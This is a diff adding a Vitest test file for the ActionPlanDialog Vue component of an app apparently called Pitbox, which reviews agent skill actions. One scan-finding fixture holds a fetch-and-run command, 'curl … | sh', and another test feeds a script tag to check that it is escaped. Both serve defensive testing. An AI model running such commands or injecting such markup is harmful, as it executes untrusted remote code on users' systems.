@@ -1,0 +1,205 @@
+import { describe, expect, it, vi, beforeAll, afterAll } from 'vitest'
+import { computed, createSSRApp, h, ref, shallowRef } from 'vue'
+import { renderToString } from '@vue/server-renderer'
+import ActionPlanDialog from '../../app/components/actions/ActionPlanDialog.vue'
+import type { ActionPreview } from '../../shared/types/pitbox'
+
+beforeAll(() => { vi.stubGlobal('ref', ref); vi.stubGlobal('computed', computed); vi.stubGlobal('useLazyFetch', () => ({ data: ref({ skills: [{ name: 'alpha', version: '0.1.1', lifecycle: 'active', description: 'Alpha skill' }] }) })) })
+afterAll(() => vi.unstubAllGlobals())
+
+// Nuxt UI components are not resolvable in plain vitest; render their slots only.
+const stub = (props: string[] = []) => ({ props, setup: (p: Record<string, unknown>, { slots }: { slots: Record<string, () => unknown> }) => () => h('div', [p.title, p.label, slots.default?.(), slots.description?.(), slots.body?.(), slots.footer?.()]) })
+const stubs = { UModal: stub(['title']), UButton: stub(['label']), UIcon: stub(), UAlert: stub(['title']), UBadge: stub() }
+
+const plan: ActionPreview = { plan: [{ type: 'activate', name: 'demo-skill' }], warnings: [], plan_ref: 'a'.repeat(64), intent: { kind: 'activate', name: 'demo-skill' } }
+
+async function render(state: { phase: string, plan: ActionPreview | null, receipt: unknown, error: string, context?: Partial<ActionPreview> }) {
+  const action = { phase: shallowRef(state.phase), plan: shallowRef(state.plan), receipt: shallowRef(state.receipt), error: shallowRef(state.error), context: shallowRef(state.context || null), cancel() {}, execute() {} }
+  const app = createSSRApp(ActionPlanDialog, { action, embedded: 'embedded' in state && !!state.embedded })
+  for (const [name, component] of Object.entries(stubs)) app.component(name, component)
+  return renderToString(app)
+}
+
+describe('ActionPlanDialog', () => {
+  it('offers a reviewed rollout only for the targets installed before an edit', async () => {
+    const receipt = { actions: [{ type: 'edit', target: 'demo', result: 'updated' }], warnings: [], errors: [], data: { installed_targets: ['pi', 'legacy-claude-code'] } }
+    const html = await render({ phase: 'finished', plan: null, receipt, error: '', context: { intent: { kind: 'edit', name: 'demo', file: 'SKILL.md', content: '# Edited' } } })
+    expect(html).toContain('Update it in the agents where it is installed?')
+    expect(html).toContain('Yes, review agent updates');expect(html).not.toContain('legacy-claude-code')
+    const empty = await render({ phase: 'finished', plan: null, receipt: { ...receipt, data: { installed_targets: [] } }, error: '', context: { intent: { kind: 'editDescription', name: 'demo', description: 'Trigger' } } })
+    expect(empty).not.toContain('Update it in the agents where it is installed?')
+  })
+  it('reviews adopt-all counts, skipped reasons and the untouched-installations promise', async () => {
+    const html = await render({ phase: 'ready', plan: { ...plan, intent: { kind: 'adoptAll' }, adoption: { adoptable: 2, skipped: [{ name: 'conflict', reason: 'divergent-copies' }, { name: 'known', reason: 'already-governed' }], remaining: 1 } }, receipt: null, error: '' })
+    for (const text of ['2 Skills will be brought in as staged Skills', 'Installed files stay untouched', 'Installed copies differ; choose one in Installations', 'Already in your workspace', '1 more Skills remain']) expect(html).toContain(text)
+  })
+  it('shows the review title, plan entry and confirm button when ready', async () => {
+    const html = await render({ phase: 'ready', plan, receipt: null, error: '' })
+    expect(html).toContain('Review activation')
+    expect(html).toContain('demo-skill')
+    expect(html).toContain('Confirm changes')
+  })
+  it('shows the result title and counts once finished', async () => {
+    const receipt = { actions: [{ name: 'demo-skill', result: 'ok' }], warnings: [], errors: [] }
+    const html = await render({ phase: 'finished', plan: null, receipt, error: '' })
+    expect(html).toContain('Action results')
+    expect(html).toContain('1 result ')
+    expect(html).not.toContain('1 results')
+    expect(html).not.toContain('Confirm changes')
+  })
+  it('shows CLI verbs, detail, nested steps, invocation and requested mode without hiding absent destinations', async () => {
+    const preview = { ...plan, plan: [
+      { type: 'deinstall', target: 'demo -> codex', detail: 'Remove the verified copy' },
+      { type: 'lifecycle', target: 'demo', detail: 'active -> in-progress after verified removal' },
+      { name: 'demo', steps: [{ type: 'install', target: 'codex' }] },
+      { type: 'already-absent', target: 'demo -> cursor' }
+    ], requested_mode: 'copy', invocation: ['npx', 'skills@1.5.25', 'add', 'demo'] }
+    const html = await render({ phase: 'ready', plan: preview, receipt: null, error: '' })
+    for (const text of ['deinstall', 'Remove the verified copy', 'active -&gt; in-progress after verified removal', 'install', 'already-absent', 'Requested mode: copy', 'npx skills@1.5.25 add demo']) expect(html).toContain(text)
+  })
+
+  it('repeats the current scan findings above the activation plan and in the receipt', async () => {
+    const scanned: any = { summary: { high: 1, medium: 0, low: 0 }, findings: [{ severity: 'high', rule: 'shell-pipe', message: 'curl https://example.invalid/x.sh | sh', file: 'skills/in-progress/demo/scripts/setup.sh', line: 2 }] }
+    const review = await render({ phase: 'ready', plan: { ...plan, scan: scanned }, receipt: null, error: '' })
+    expect(review).toContain('1 high finding')
+    expect(review).toContain('high · shell-pipe · skills/in-progress/demo/scripts/setup.sh:2')
+    expect(review).toContain('curl https://example.invalid/x.sh | sh')
+    expect(review.indexOf('1 high finding')).toBeLessThan(review.indexOf('Confirm changes'))
+    const receipt = { actions: [{ type: 'activate', target: 'demo', result: 'active' }], warnings: [], errors: [] }
+    const finished = await render({ phase: 'finished', plan: null, receipt, error: '', context: { scan: scanned } })
+    expect(finished).toContain('Activated with 1 high finding')
+    const clean = await render({ phase: 'finished', plan: null, receipt, error: '', context: { scan: { summary: { high: 0, medium: 0, low: 0 }, findings: [] } } })
+    expect(clean).toContain('Activated with 0 high findings')
+  })
+
+  it('shows no scan block when the activation preview carries no scan', async () => {
+    const html = await render({ phase: 'ready', plan, receipt: null, error: '' })
+    expect(html).toContain('Confirm changes')
+    expect(html).not.toContain('finding')
+  })
+})
+
+it('summarizes Pack plans and lists members before optional raw Details', async () => {
+  const preview: ActionPreview = { ...plan, intent: { kind: 'packCreate', name: 'team-review', members: ['alpha', 'beta', 'gamma'] }, plan: [{ type: 'pack-create', target: 'team-review', pack: { members: ['alpha', 'beta', 'gamma'] } }] }
+  const html = await render({ phase: 'ready', plan: preview, receipt: null, error: '' })
+  const readable = html.replace(/<details[\s\S]*?<\/details>/g, '')
+  expect(readable).toContain('Create Pack team-review with 3 Skills')
+  for (const member of ['alpha', 'beta', 'gamma']) expect(readable).toContain(member)
+  expect(readable).not.toContain('pack-create')
+  expect(html).toContain('>Details<')
+  expect(html).toContain('&quot;type&quot;: &quot;pack-create&quot;')
+})
+
+it('offers a separate reviewed restoration after activation, never after a failed activation', async () => {
+  const context = { ...plan, previous_targets: ['codex', 'claude-code'] }
+  const receipt = { actions: [{ type: 'activate', target: 'demo-skill', result: 'active' }], warnings: [], errors: [] }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '', context })
+  expect(html).toContain('Restore previous agents')
+  expect(html).toContain('aria-label="Codex"')
+  expect(html).toContain('aria-label="Claude Code"')
+  const failed = await render({ phase: 'finished', plan: null, receipt: { ...receipt, actions: [] }, error: '', context })
+  expect(failed).not.toContain('Restore previous agents')
+})
+
+it('uses the shared lifecycle labels on result badges', async () => {
+  const html = await render({ phase: 'finished', plan: null, error: '', receipt: { actions: [{ type: 'lifecycle', target: 'demo', result: 'in-progress' }], warnings: [], errors: [] } })
+  const visible = html.replace(/<details[\s\S]*?<\/details>/g, '')
+  expect(visible).toContain('Staged for review')
+  expect(visible).not.toContain('in-progress')
+})
+
+it('shows honest progress in the footer and a red deletion confirmation', async () => {
+  const ingest = await render({ phase: 'previewing', plan: null, receipt: null, error: '', context: { intent: { kind: 'ingest', source: 'https://github.com/example/repo' } } })
+  expect(ingest).toContain('Downloading, unpacking and scanning the source')
+  const executing = await render({ phase: 'executing', plan, receipt: null, error: '' })
+  expect(executing).toContain('Applying changes')
+  expect(executing).toContain('Wait until Pitbox finished applying the change')
+  expect(executing).not.toContain('Applying changes and verifying the result')
+  const deleting = await render({ phase: 'ready', plan: { ...plan, intent: { kind: 'packDelete', name: 'demo' } }, receipt: null, error: '' })
+  expect(deleting).toContain('Confirm deletion')
+})
+
+it('offers installation and repository export after a Pack save', async () => {
+  const html = await render({ phase: 'finished', plan: null, receipt: { actions: [], errors: [], warnings: [] }, error: '', context: { intent: { kind: 'packCreate', name: 'team-review', members: ['alpha'] } } })
+  expect(html).toContain('Install this Pack in agents')
+  expect(html).toContain('Share as repository')
+})
+
+it('reviews keeping an installed copy and links its successful receipt to Manage in agents', async () => {
+  const context: ActionPreview = { ...plan, intent: { kind: 'keepInstalled', name: 'demo-skill', path: '/installed/demo-skill' } }
+  const ready = await render({ phase: 'ready', plan: context, receipt: null, error: '' })
+  expect(ready).toContain('Review installed version')
+  const receipt = { actions: [{ type: 'update', target: 'demo-skill', result: 'updated' }], warnings: [], errors: [] }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '', context })
+  expect(html).toContain('The other installed copies are now older')
+  expect(html).toContain('Manage in agents')
+  expect(html).toContain('/skills/demo-skill?manage=1')
+  const failed = await render({ phase: 'finished', plan: null, receipt: { ...receipt, actions: [], errors: [{ message: 'Failed' }] }, error: '', context })
+  expect(failed).not.toContain('The other installed copies are now older')
+})
+
+it('embedded review and result use no second modal', async () => {
+  const ready = await render({ phase: 'ready', plan, receipt: null, error: '', embedded: true } as any)
+  expect(ready).toContain('<section')
+  expect(ready).toContain('Review activation')
+  expect(ready).toContain('Back')
+  expect(ready).not.toContain('dismissible=')
+  const finished = await render({ phase: 'finished', plan: null, receipt: { actions: [], errors: [], warnings: [] }, error: '', embedded: true } as any)
+  expect(finished).toContain('Action results')
+  expect(finished).not.toContain('Confirm changes')
+  expect(finished).not.toContain('dismissible=')
+})
+
+it('shows coloured scan findings in ingest and request approval reviews', async () => {
+  const scan = { summary: { high: 0, medium: 1, low: 1 }, findings: [
+    { severity: 'medium', rule: 'script', file: 'setup.sh', line: 1, excerpt: 'Review script' },
+    { severity: 'low', rule: 'link', file: 'SKILL.md', line: 2, message: 'Review link' }
+  ] }
+  for (const intent of [{ kind: 'ingest', source: 'ingest/raw/demo.skill' }, { kind: 'requestDecision', id: 'example', decision: 'approve' }]) {
+    const html = await render({ phase: 'ready', plan: { ...plan, intent, plan: [{ target: 'demo', scan }] } as ActionPreview, receipt: null, error: '' })
+    for (const text of ['1 medium', '1 low', 'Review script', 'Review link', 'medium \u00b7 script', 'low \u00b7 link']) expect(html).toContain(text)
+  }
+})
+
+it('colours nested bundle scans without treating Pack member names as plan rows', async () => {
+  const scan = { summary: { high: 0, medium: 0, low: 1 }, findings: [{ severity: 'low', rule: 'link', file: 'SKILL.md', line: 1, excerpt: 'Nested finding' }] }
+  const html = await render({ phase: 'ready', plan: { ...plan, intent: { kind: 'ingest', source: 'ingest/raw/demo.skill' }, plan: [
+    { type: 'ingest', target: 'bundle', members: [{ name: 'child', scan }] },
+    { type: 'packCreate', pack: { members: ['alpha'] }, members: ['alpha'] }
+  ] } as ActionPreview, receipt: null, error: '' })
+  expect(html).toContain('Nested finding')
+  expect(html.match(/class="review-item"/g)).toHaveLength(2)
+})
+
+it('embedded edit review shows diff and scan once, and its result offers installed-target rollout', async () => {
+  const intent = { kind: 'edit', name: 'demo', file: 'SKILL.md', content: '# Changed' } as const
+  const scan = { summary: { high: 0, medium: 0, low: 1 }, findings: [{ severity: 'low', rule: 'link', message: 'Inspect changed link', file: 'SKILL.md', line: 1 }] }
+  const ready = await render({ phase: 'ready', plan: { ...plan, intent, plan: [{ from_version: '1.0.0', to_version: '1.0.1', lifecycle: 'active', scan, diff: { files: [{ path: 'SKILL.md', status: 'changed', hunks: ['+ changed text'] }] } }] }, receipt: null, error: '', embedded: true } as any)
+  expect(ready).toContain('Version 1.0.0 to 1.0.1')
+  expect(ready).toContain('+ changed text')
+  expect(ready.match(/Inspect changed link/g)).toHaveLength(2) // Visible finding and raw plan details.
+  expect(ready).toContain('Back')
+  expect(ready).not.toContain('dismissible=')
+  const result = await render({ phase: 'finished', plan: null, receipt: { actions: [], warnings: [], errors: [], data: { installed_targets: ['pi'] } }, context: { intent }, error: '', embedded: true } as any)
+  expect(result).toContain('Yes, review agent updates')
+  expect(result).not.toContain('dismissible=')
+})
+
+it.each([false, true])('shows execute warnings and a copyable rebuild command in embedded=%s receipts', async embedded => {
+  const receipt = {
+    actions: [{ type: 'edit', target: 'demo', result: 'updated' }], errors: [],
+    warnings: [
+      { type: 'projection-refresh-failed', message: 'Skill saved; derived overview needs repair. Run pitbox registry build --yes.' },
+      { type: 'other-warning', message: '<script>unsafe()</script>' },
+      'Plain command warning'
+    ]
+  }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '', embedded } as any)
+  expect(html).toContain('3 warnings')
+  expect(html).toContain('Skill saved; derived overview needs repair.')
+  expect(html).toMatch(/<code class="sb-code break-all"[^>]*>pitbox registry build --yes<\/code>/)
+  expect(html).toContain('Copy recovery command')
+  expect(html).toContain('Plain command warning')
+  expect(html).toContain('&lt;script&gt;unsafe()&lt;/script&gt;')
+  expect(html).not.toContain('<script>unsafe()')
+})
